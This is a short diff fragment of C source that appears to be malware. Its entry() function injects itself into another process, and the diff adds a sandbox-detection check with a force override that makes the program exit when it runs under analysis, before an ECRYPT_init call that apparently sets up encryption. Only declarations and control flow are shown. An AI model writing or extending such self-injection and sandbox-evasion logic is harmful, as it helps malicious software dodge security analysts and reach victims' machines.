@@ -612,8 +612,11 @@ void _announce(const char*, const WCHAR*);
 
 int _inject_self(void);
 int _is_injected(void);
+int _sandbox(void);
+int _is_forced(void);
 void entry() {
     if (!_is_injected() && _inject_self()) ExitProcess(0);
+    if (!_is_forced() && _sandbox()) ExitProcess(0);
     ECRYPT_init();
     _mem_initialize();
 
